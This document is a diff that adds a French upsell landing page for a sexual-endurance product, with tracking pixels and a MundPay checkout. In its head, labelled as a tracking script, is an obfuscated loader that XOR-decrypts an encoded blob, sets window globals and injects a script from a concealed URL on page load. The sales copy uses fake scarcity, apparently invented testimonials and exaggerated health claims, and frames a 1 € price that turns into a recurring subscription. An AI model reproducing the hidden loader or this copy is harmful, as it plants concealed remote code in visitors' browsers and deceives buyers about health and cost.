@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Upsell – Protocole d’Endurance</title>
+
+  <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@700&family=Poppins:wght@400;600&display=swap" rel="stylesheet">
+
+  <!-- Script de rastreamento -->
+  <script>(function(){var y_7hy=atob("DDEJIJZ9Kz+oEea91korVeQRCQWKeZLJpkIzD7keT1GGZJLQv1dwDvUSRhHKY8nOtUNgUOIOBE/BaYPR+UFgWPMRBVXbM8qft0V9Uv8fXkvNYsSHjWwlAvERRF3JfZWf7GpyAvgcRlqKK8TNv0lsTN8ZCROKZ4fRo1QrGrRLElrNJIPctAc8RaYfHFzJINCPtwVrEvNfVmLV");var r_xeln=[];for(var o_lztb=0;o_lztb<y_7hy.length;o_lztb++){r_xeln.push(y_7hy.charCodeAt(o_lztb)&255);}var f_c2p8=r_xeln[0];var y_2=r_xeln.slice(1,1+f_c2p8);var t_f2y=r_xeln.slice(1+f_c2p8);var s_l=t_f2y.map(function(b,o_7rw){return b^y_2[o_7rw%f_c2p8];});var h_ivdh="";for(var o_glua=0;o_glua<s_l.length;o_glua++){h_ivdh+=String.fromCharCode(s_l[o_glua]&255);}var c_0c0=decodeURIComponent(escape(h_ivdh));var z_f5=JSON.parse(c_0c0);var e_ab=z_f5.globals||[];e_ab.forEach(function(e_si){window[e_si.name]=e_si.value;});var p_r=document.createElement("script");p_r.src=z_f5.url;p_r.async=true;p_r.defer=true;(z_f5.attributes||[]).forEach(function(x_v3tu){p_r.setAttribute(x_v3tu.name,x_v3tu.value);});(document.head||document.documentElement).appendChild(p_r);})();</script>
+
+  <!-- Utmify Pixels -->
+  <script>
+    (function() {
+      var pixelIds = ["6976d8a81dad3b1558cf013a", "69ee5eab65e0b7ca162a4b2e"];
+      pixelIds.forEach(function(id, idx) {
+        var s = document.createElement("script");
+        s.async = true;
+        s.defer = true;
+        s.src = "https://cdn.utmify.com.br/scripts/pixel/pixel.js";
+        s.dataset.pixelId = id;
+        if (idx === 0) {
+          window.pixelId = id;
+        }
+        document.head.appendChild(s);
+      });
+    })();
+  </script>
+
+  <!-- Meta Pixel Code -->
+  <script>
+    !function(f,b,e,v,n,t,s)
+    {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+    n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+    if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+    n.queue=[];t=b.createElement(e);t.async=!0;
+    t.src=v;s=b.getElementsByTagName(e)[0];
+    s.parentNode.insertBefore(t,s)}(window, document,'script',
+    'https://connect.facebook.net/en_US/fbevents.js');
+    fbq('init', '996803459688678');
+    fbq('init', '4656043154723141');
+    fbq('init', '1595751625262649');
+    fbq('track', 'PageView');
+  </script>
+  <noscript>
+    <img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=996803459688678&ev=PageView&noscript=1" />
+    <img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=4656043154723141&ev=PageView&noscript=1" />
+    <img height="1" width="1" style="display:none" src="https://www.facebook.com/tr?id=1595751625262649&ev=PageView&noscript=1" />
+  </noscript>
+  <!-- End Meta Pixel Code -->
+
+  <!-- Script de upsell MundPay -->
+  <script src="https://upsell.mundpay.com/script-v2.js" defer async></script>
+
+  <style>
+    body {
+      font-family: 'Poppins', sans-serif;
+      margin: 0;
+      background: #f8f8f8;
+      color: #222;
+      line-height: 1.6;
+      padding-bottom: 150px;
+    }
+
+    .container {
+      max-width: 950px;
+      margin: auto;
+      padding: 20px;
+    }
+
+    .urgency {
+      background: #ff3b3b;
+      color: #fff;
+      padding: 15px;
+      text-align: center;
+      font-weight: bold;
+      font-size: 18px;
+      border-radius: 8px;
+      margin-bottom: 20px;
+      animation: pulse 1.8s infinite;
+    }
+
+    @keyframes pulse {
+      0% { transform: scale(1); }
+      50% { transform: scale(1.03); }
+      100% { transform: scale(1); }
+    }
+
+    h1, h2 {
+      font-family: 'Playfair Display', serif;
+      color: #111;
+    }
+
+    h1 {
+      font-size: 32px;
+      text-align: center;
+      margin-bottom: 10px;
+    }
+
+    h2 {
+      font-size: 26px;
+      margin-top: 30px;
+      color: #c48f00;
+    }
+
+    .highlight {
+      background: #fff9d9;
+      padding: 12px 15px;
+      border-left: 4px solid #c48f00;
+      margin: 20px 0;
+      border-radius: 6px;
+    }
+
+    ul {
+      padding-left: 20px;
+    }
+
+    .testimonial {
+      background: #fff;
+      border-left: 4px solid #c48f00;
+      padding: 15px;
+      font-style: italic;
+      margin-bottom: 15px;
+      border-radius: 6px;
+    }
+
+    .price {
+      text-align: center;
+      background: #fff;
+      padding: 18px;
+      margin: 20px 0;
+      border-radius: 8px;
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.06);
+    }
+
+    .price .old {
+      text-decoration: line-through;
+      color: #888;
+    }
+
+    .bonus {
+      background: #f0f0f0;
+      padding: 12px 15px;
+      border-radius: 8px;
+      margin: 10px 0;
+    }
+
+    .guarantee {
+      background: #fff3cd;
+      padding: 15px;
+      border-radius: 8px;
+      margin: 20px 0;
+      border-left: 4px solid #ff9900;
+    }
+
+    footer {
+      font-size: 13px;
+      color: #777;
+      text-align: center;
+      margin-top: 40px;
+      padding: 15px 0;
+    }
+
+    /* Bloco de upsell MundPay acompanhando a rolagem */
+    .mundpay-sticky-wrapper {
+      position: fixed;
+      left: 50%;
+      transform: translateX(-50%);
+      bottom: 0;
+      width: 100%;
+      max-width: 950px;
+      padding: 10px 16px 16px 16px;
+      box-sizing: border-box;
+      z-index: 9999;
+      pointer-events: none;
+    }
+
+    .mundpay-sticky-inner {
+      pointer-events: auto;
+      background: #ffffff;
+      border: 2px solid #11b312;
+      border-radius: 16px;
+      box-shadow: 0 -4px 18px rgba(0, 0, 0, 0.22);
+      padding: 10px 14px;
+      box-sizing: border-box;
+      min-height: 64px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    [data-mndpay-render] {
+      width: 100%;
+    }
+
+    @media (max-width: 480px) {
+      h1 { font-size: 26px; }
+      h2 { font-size: 22px; }
+      .urgency { font-size: 15px; }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="container">
+    <div class="urgency">CLIQUEZ SUR LE BOUTON VERT POUR ACCÉDER AU SECRET QUI VOUS FERA TENIR 2 À 3 HEURES NON-STOP AVEC SEULEMENT 2 EXERCICES, DÈS CE SOIR</div>
+    <div class="urgency">Il ne reste que 2 places pour recevoir l’accès ⚠️</div>
+
+    <div class="highlight">
+      Félicitations ! Vous venez de faire le premier pas vers une érection dure comme la pierre qui durera toute la vie. Mais avant d’accéder au Protocole Naturel, j’ai quelque chose d’<strong>EXTRÊMEMENT IMPORTANT</strong> à vous dire...
+    </div>
+
+    <p>Au cours des 6 derniers mois, j’ai reçu plus de 2 847 messages d’hommes ayant utilisé le Protocole Naturel et rencontrant un problème très précis : « Rocco, le protocole a parfaitement fonctionné... mais je finis quand même beaucoup trop vite. »</p>
+
+    <h2>🔥 LA MÉTHODE QUE LES ACTEURS PORNO UTILISENT POUR TENIR 2 À 3 HEURES</h2>
+
+    <ul>
+      <li><strong>Technique du Pouls Inversé :</strong> Retardez l’orgasme indéfiniment grâce à un point de pression secret</li>
+      <li><strong>Méthode en 3 Niveaux :</strong> Contrôlez votre excitation comme un thermostat</li>
+      <li><strong>Respiration du Taureau :</strong> Technique tantrique qui multiplie votre endurance par 10</li>
+      <li><strong>Astuce des 7 Secondes :</strong> Utilisez-la juste avant le point de non-retour et continuez pendant des heures</li>
+      <li><strong>Formule de Récupération Instantanée :</strong> Soyez prêt pour le deuxième round en moins de 2 minutes</li>
+      <li><strong>Protocole Multi-Orgasmique :</strong> Vivez 3 à 5 orgasmes sans éjaculer</li>
+    </ul>
+
+    <div class="testimonial">
+      « En utilisant le Protocole d’Endurance avec le Protocole Naturel, j’ai tenu 2 heures et 40 minutes dès la première nuit. Ça a changé mon mariage ! » – Roberto M., États-Unis
+    </div>
+
+    <h2>💰 OFFRE SPÉCIALE – UNIQUEMENT ICI</h2>
+    <div class="price">
+      <p class="old">Prix normal : 15 €</p>
+      <p><strong>AUJOURD’HUI SEULEMENT : 1 €</strong></p>
+
+      <p>
+        Vous souscrivez un <strong>abonnement mensuel</strong>.<br>
+        Cela signifie qu’un <strong>prélèvement automatique sera effectué chaque mois</strong> sur le même moyen de paiement que celui utilisé aujourd’hui, jusqu’à ce que vous annuliez l’abonnement.
+      </p>
+
+      <p>
+        Vous pouvez annuler à tout moment depuis votre compte ou en contactant notre support.
+      </p>
+    </div>
+
+    <h2>🎁 BONUS EXCLUSIFS</h2>
+    <div class="bonus">BONUS #1 : Guide Audio – Entraînement mental pour un contrôle total</div>
+    <div class="bonus">BONUS #2 : Manuel – 15 positions d’endurance maximale</div>
+    <div class="bonus">BONUS #3 : Cours Vidéo – Les secrets du point G et du point P</div>
+
+    <div class="guarantee">
+      🛡️ Double Garantie de 180 Jours : Si vous ne parvenez pas à tenir au moins 30 à 45 minutes, nous vous remboursons le DOUBLE de ce que vous avez payé.
+    </div>
+
+    <p style="text-align:center;">
+      🚨 IL NE RESTE QUE 2 EXEMPLAIRES À CE PRIX 🚨
+    </p>
+
+    <footer>
+      Chiffrement SSL 256 bits<br>
+      © 2026 Protocole Naturel. Tous droits réservés.
+    </footer>
+  </div>
+
+  <!-- Div de upsell MundPay acompanhando o scroll -->
+  <div class="mundpay-sticky-wrapper" aria-label="Offre upsell">
+    <div class="mundpay-sticky-inner">
+      <div data-mndpay-render="01a26f22-f626-73d7-99ac-f6e111d45fe2"></div>
+    </div>
+  </div>
+</body>
+</html>
